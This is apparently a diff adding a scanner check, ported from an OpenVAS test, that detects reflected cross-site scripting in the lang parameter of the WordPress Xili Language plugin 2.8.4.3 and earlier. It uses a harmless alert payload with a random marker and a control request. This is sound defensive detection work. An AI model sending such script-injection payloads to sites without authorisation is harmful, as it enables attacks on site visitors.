@@ -1,0 +1,93 @@
+# WordPress Xili Language plugin 2.8.4.3 and earlier — reflected cross-site scripting in the lang parameter
+#
+# The plugin prints the lang request parameter into the lang attribute of the page's html tag. WordPress only
+# escapes the quote with a backslash, which does not close the attribute out of a script context, so a value that
+# starts with a quote and a markup character adds a script element to the page.
+#
+# Detection (QoD 70, read-only): under the web root and /wordpress, GET /?lang=%22><script>alert(<random>)</script>
+# (the source's request with a random marker); the reply must carry the script element right after the escaped
+# quote in the lang attribute, while the same value sent in a different parameter must not return it (a server
+# that echoes any query is not reported).
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_wordpress_xililanguage_plugin_xss_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: the payload carries a random marker and a control request rules out echo servers.
+uid: cf927e2d-6361-4b82-83ce-010a9bbfbb91
+name: "WordPress Xili Language plugin lang parameter reflected cross-site scripting"
+description: |
+  The Xili Language plugin for WordPress reflects the lang request parameter into the lang attribute of the page
+  without escaping markup, which allows cross-site scripting.
+
+  This check requests the home page under the web root and /wordpress with a lang value that starts with a quote
+  and adds a script element carrying a random marker. The issue is reported when the reply returns the element
+  right after the lang attribute, while the same value sent in another parameter does not return it. Nothing is
+  written to the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [wordpress, xili-language, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2013/gb_wordpress_xililanguage_plugin_xss_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ tag: "<script>alert(" + m + ")</script>", enc: "%22%3E%3Cscript%3Ealert(" + m + ")%3C/script%3E" }
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["", "/wordpress"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{base}}/?lang={{sc.enc}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{base}}/?noctis={{sc.enc}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "resp.status > 0 && type_of(resp.body) == \"string\" && stridx(resp.body, sc.tag) >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: resp.status > 0 && type_of(resp.body) == "string" && stridx(resp.body, " lang=\"\\\"><script>alert(") >= 0 && stridx(resp.body, sc.tag) >= 0 && type_of(ctl.body) == "string" && ctl.status > 0 && stridx(ctl.body, sc.tag) < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress Xili Language plugin lang parameter reflected cross-site scripting"
+        description: "A request to the home page with a script element in the lang parameter returned the element in the lang attribute of the page, while the same value in another parameter did not: the parameter is reflected and the page is open to cross-site scripting."
+        remediation: "Update the Xili Language plugin to a release that escapes the lang parameter, or deactivate it."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{base}}/?lang=\"><script>alert(marker)</script> reflected the script element after the lang attribute"
+      stop: true
